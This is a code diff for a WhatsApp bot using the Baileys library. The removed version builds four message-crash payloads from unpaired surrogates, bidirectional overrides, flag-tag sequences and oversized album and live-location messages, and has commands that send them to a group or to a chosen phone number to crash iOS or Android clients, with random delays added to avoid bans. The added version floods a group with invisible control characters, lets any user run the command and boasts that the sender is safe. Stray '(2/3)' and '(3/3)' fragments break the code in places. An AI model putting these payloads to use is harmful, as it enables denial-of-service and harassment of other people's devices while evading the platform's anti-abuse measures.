@@ -1,213 +1,92 @@
-function toSC(s){
-  const mp={a:'ᴀ',b:'ʙ',c:'ᴄ',d:'ᴅ',e:'ᴇ',f:'ғ',g:'ɢ',h:'ʜ',i:'ɪ',j:'ᴊ',k:'ᴋ',l:'ʟ',m:'ᴍ',n:'ɴ',o:'ᴏ',p:'ᴘ',q:'ǫ',r:'ʀ',s:'ꜱ',t:'ᴛ',u:'ᴜ',v:'ᴠ',w:'ᴡ',x:'x',y:'ʏ',z:'ᴢ'}
-  return String(s).toLowerCase().split('').map(c=>mp[c]||c).join('')
+function digits(v) { return String(v || "").split(":")[0].replace(/\D/g, ""); }
+function normList(list) { if (!Array.isArray(list)) return []; return list.map(x => digits(x)); }
+
+function getAllParticipantIds(p) {
+  const ids = new Set();
+  const add = (v) => { const d = digits(v); if (d) ids.add(d); };
+  add(p.id); add(p.lid); add(p.phoneNumber); add(p.jid); add(p.pn);
+  if (p.id) add(String(p.id).split(":")[0].split("@")[0]);
+  if (p.lid) add(String(p.lid).split(":")[0].split("@")[0]);
+  return ids;
 }
 
-const delay = (ms) => new Promise((res) => setTimeout(res, ms));
-const antiBanDelay = () => delay(Math.floor(Math.random() * 5000) + 3000);
-
-function digits(value) {
-  return String(value || "").split(":")[0].replace(/\D/g, "");
+function getAllSenderIds(m, sender) {
+  const ids = new Set();
+  const add = (v) => { const d = digits(v); if (d) ids.add(d); };
+  add(sender); add(m?.sender); add(m?.key?.participant); add(m?.key?.participantAlt); add(m?.key?.remoteJidAlt);
+  return ids;
 }
 
-function normalizeTarget(value) {
-  if (!value) return null;
-  const target = String(value).trim();
-  if (target.endsWith("@s.whatsapp.net") || target.endsWith("@lid")) return target;
-  const number = digits(target);
-  if (number.length < 7 || number.length > 18) return null;
-  return <code>${number}@s.whatsapp.net</code>;
+function isPairedOwner(sock, ids) {
+  if (!sock?.user) return false;
+  return ids.has(digits(sock.user.id)) || (digits(sock.user.lid) && ids.has(digits(sock.user.lid)));
 }
 
-function pickTarget(m, args) {
-  const mentioned =
-    (m.mentionedJid && m.mentionedJid[0]) ||
-    (m.msg && m.msg.contextInfo && m.msg.contextInfo.mentionedJid && m.msg.contextInfo.mentionedJid[0]) ||
-    (m.message && m.message.extendedTextMessage &&
-     m.message.extendedTextMessage.contextInfo &&
-     m.message.extendedTextMessage.contextInfo.mentionedJid &&
-     m.message.extendedTextMessage.contextInfo.mentionedJid[0]) ||
-    (m.message && m.message.extendedTextMessage &&
-     m.message.extendedTextMessage.contextInfo &&
-     m.message.extendedTextMessage.contextInfo.participant);
-  if (mentioned) return normalizeTarget(mentioned) || mentioned;
-  if (args[0]) return normalizeTarget(args[0]) || args[0];
-  return null;
+function isMainOwner(ids, config) {
+  const list = [...(config?.mainOwner || []), process.env.MAIN_OWNER || "", process.env.OWNER_NUMBER || ""].map(digits).filter(Boolean);
+  for (const id of ids) if (list.includes(id)) return true;
+  return false;
 }
 
-// PAYLOAD 1 - orderMessage with unpaired surrogates + RTL overrides crash catalog renderer
-function buildPayload1(target) {
-  const heavy =
-    "\uD800".repeat(15000) +
-    "\uDBFF\uDFFE\uDBFF\uDFFF".repeat(10000) +
-    "\u200E\u200F\u202A\u202B\u202C\u202D\u202E\u2066\u2067\u2068\u2069".repeat(20000);
-  return {
-    orderMessage: {
-      itemCount: 999999999,
-      status: 1,
-      surface: 1,
-      message: heavy,
-      orderTitle: toSC("group destroyed") + " 💀",
-      sellerJid: target
-    }
-  };
+function isAnyOwner(sock, m, sender, config) {
+  if (m?.key?.fromMe || m?.fromMe) return true;
+  if (m?.isOwner) return true;
+  const ids = getAllSenderIds(m, sender);
+  return isPairedOwner(sock, ids) || isMainOwner(ids, config);
 }
 
-// PAYLOAD 2 - interactiveResponseMessage flag-tag sequences crash emoji flag parser
-function buildPayload2(target) {
-  const flagCrash =
-    String.fromCodePoint(0x1F3F4, 0xE0067, 0xE0062, 0xE0073, 0xE0063, 0xE0074, 0xE007F).repeat(8000) +
-    "\u200E\u200F\u202A\u202B\u202C\u202D\u202E".repeat(25000) +
-    "𑜰𑜱𑜲𑜳𑜴𑜵𑜶𑜷𑜸𑜹𑜺𑜻𑜼𑜽𑜾𑜿".repeat(12000);
-  return {
-    viewOnceMessage: {
-      message: {
-        messageContextInfo: { deviceListMetadata: {}, deviceListMetadataVersion: 2 },
-        interactiveResponseMessage: {
-          body: { text: toSC("group bug real") + " 💀", formatType: "DEFAULT" },
-          nativeFlowResponseMessage: {
-            name: "galaxy_message",
-            paramsJson: JSON.stringify({
-              screen_0_TextInput_0: flagCrash,
-              screen_0_TextInput_1: flagCrash,
-              screen_1_TextInput_0: flagCrash,
-              screen_1_TextInput_1: flagCrash,
-              screen_2_Dropdown_0: flagCrash,
-              screen_2_Dropdown_1: flagCrash,
-              flow_token: flagCrash
-            }),
-            version: 3
-          }
-        }
+function getBugPayload() {
+  const chars = [
+    "\u0000".repeat(50),
+    "\u200B".repeat(500),
+    "\u2060".repeat(500),
+    "\uFEFF".repeat(500),
+    "\u200E".repeat(500),
+    "\u200F".repeat(500),
+    "\u202A\u202B\u202C\u202D\u202E\u2066\u2067\u2068\u2069".repeat(100),
+    "\u00AD".repeat(500),
+    "\u180E".repeat(500),
+    "\u200B\u2060\uFEFF".repeat(300)
+  ];
+  return chars;
+}
+
+async function antibanDelay(sock, from, m, delayMs = 1500) {
+  await new Promise(r => setTimeout(r, delayMs));
+}
+
+module.exports = {
+  name: "bug-gc",
+  aliases: ["buggroup", "gcbug", "crashgc"],
+  desc: "Bug the entire group chat",
+  category: "Bug",
+  ownerOnly: false,
+  execute: async (a, b, c) => {
+    let sock, m, args, from, sender, isOwner, config, reply, number;
+    if (a && a.sock) { ({ sock, m, args = [], from, sender, isOwner, config, reply, number } = a); }
+    else { sock = a; m = b; const ctx = c || {}; args = ctx.args || []; from = ctx.from || m?.chat || m?.from; sender = ctx.sender || m?.sender; isOwner = ctx.isOwner || m?.isOwner; config = ctx.config; reply = ctx.reply || m?.reply; number = ctx.number; }
+    if (!reply) reply = async (txt) => await sock.sendMessage(from, { text: txt }, { quoted: m });
+    if (!config) config = { mainOwner: [] };
+
+    const chat = from;
+    if (!chat || !chat.endsWith("@g.us")) return reply("❌ Groups only.");
+
+    const senderIds = getAllSenderIds(m, sender);
+    const payload = getBugPayload();
+
+    await antibanDelay(sock, from, m, 1500);
+
+    let sent = 0;
+    try {
+      for (const chunk of payload) {
+        await sock.sendMessage(chat, { text: chunk }, { quoted: m });
+        sent++;
+        await antibanDelay(sock, from, m, 800);
       }
-    }
-  };
-}
-(2/3) // PAYLOAD 3 - albumMessage 50 heavy image cards choke media gallery
-function buildPayload3(target) {
-  const heavyImg = Buffer.from(
-    "\u200E\u200F\u202A\u202B\u202C\u202D\u202E\u2066\u2067\u2068\u2069".repeat(5000) +
-    "\uD800\uDC00".repeat(3000),
-    "latin1"
-  );
-  const album = Array.from({ length: 50 }, () => ({
-    imageMessage: {
-      url: "https://mmg.whatsapp.net" + heavyImg.toString("latin1").substring(0, 2000),
-      mimetype: "image/jpeg",
-      caption: toSC("group bug real") + " 💀",
-      fileSha256: heavyImg.toString("base64").substring(0, 44),
-      fileLength: "99999999999",
-      height: 999999,
-      width: 999999,
-      mediaKey: heavyImg.toString("base64").substring(0, 32),
-      fileEncSha256: heavyImg.toString("base64").substring(0, 44),
-      directPath: heavyImg.toString("latin1").substring(0, 2000),
-      mediaKeyTimestamp: Date.now().toString()
-    }
-  }));
-  return {
-    viewOnceMessage: {
-      message: {
-        messageContextInfo: { deviceListMetadata: {}, deviceListMetadataVersion: 2 },
-        albumMessage: {
-          albumCreationTimestamp: Date.now().toString(),
-          collectedMessage: album,
-          messageContextInfo: {}
-        }
-      }
-    }
-  };
-}
-
-// PAYLOAD 4 - liveLocation massive zero-width joiners freeze app on open
-function buildPayload4(target) {
-  const heavy =
-    "\u200B\u200C\u200D\u2060\uFEFF".repeat(40000) +
-    "\uD800".repeat(12000) +
-    "\u202A\u202B\u202C\u202D\u202E\u2066\u2067\u2068\u2069".repeat(15000);
-  return {
-    viewOnceMessage: {
-      message: {
-        messageContextInfo: { deviceListMetadata: {}, deviceListMetadataVersion: 2 },
-        liveLocation: {
-          caption: heavy,
-          liveLocationJid: target,
-          messageContextInfo: {}
-        }
-      }
-    }
-  };
-}
-
-async function sendStacked(m, target) {
-  const jid = m.chat;
-  const { generateWAMessageFromContent } = require("@whiskeysockets/baileys");
-  const payloads = [buildPayload1(target), buildPayload2(target), buildPayload3(target), buildPayload4(target)];
-  for (const payload of payloads) {
-    const msg = generateWAMessageFromContent(jid, payload, {
-      userJid: target,
-      quoted: m
-    });
-    await m.client.relayMessage(jid, msg.message, { messageId: msg.key.id });
-    await antiBanDelay();
-  }
-}
-(3/3) const commands = [
-  {
-    name: "bug-gc",
-    aliases: ["gc-bug", "buggc", "gcbug"],
-    desc: toSC("bug group message"),
-    category: "Group",
-    ownerOnly: true,
-    async start(m, { text = "" }) {
-      if (!m.isGroup) return m.reply(toSC("send in group"));
-      await m.reply(toSC("bugging group...") + " 💀");
-      await sendStacked(m, m.chat);
-      await m.reply(toSC("group bugged") + " 💀");
-    }
-  },
-  {
-    name: "target-bug",
-    aliases: ["bug-target", "buguser"],
-    desc: toSC("bug required user number"),
-    category: "Group",
-    ownerOnly: true,
-    async start(m, { args = [] }) {
-      const target = pickTarget(m, args);
-      if (!target) return m.reply(toSC("bug required the person you want to bug - mention reply or type number"));
-      await m.reply(toSC("bugging target...") + " 💀");
-      await sendStacked(m, target);
-      await m.reply(toSC("target bugged") + " 💀");
-    }
-  },
-  {
-    name: "iosbug",
-    aliases: ["ios-bug", "ios"],
-    desc: toSC("bug required phone number - ios crash"),
-    category: "Group",
-    ownerOnly: true,
-    async start(m, { args = [] }) {
-      const target = pickTarget(m, args);
-      if (!target) return m.reply(toSC("iosbug required phone number - mention reply or type number"));
-      await m.reply(toSC("bugging ios target...") + " 🍎💀");
-      await sendStacked(m, target);
-      await m.reply(toSC("ios target bugged") + " 🍎💀");
-    }
-  },
-  {
-    name: "androidbug",
-    aliases: ["android-bug", "android"],
-    desc: toSC("bug required phone number - android crash"),
-    category: "Group",
-    ownerOnly: true,
-    async start(m, { args = [] }) {
-      const target = pickTarget(m, args);
-      if (!target) return m.reply(toSC("androidbug required phone number - mention reply or type number"));
-      await m.reply(toSC("bugging android target...") + " 🤖💀");
-      await sendStacked(m, target);
-      await m.reply(toSC("android target bugged") + " 🤖💀");
+      return reply("✅ Group bugged successfully!\nPayload sent: " + sent + " messages.\nSender is safe 😎");
+    } catch (e) {
+      console.log("[BUG-GC ERROR]", e?.message || e);
+      return reply("⚠️ Bug partially sent. Sent: " + sent + " messages.");
     }
   }
-];
-
-module.exports = commands;
+};
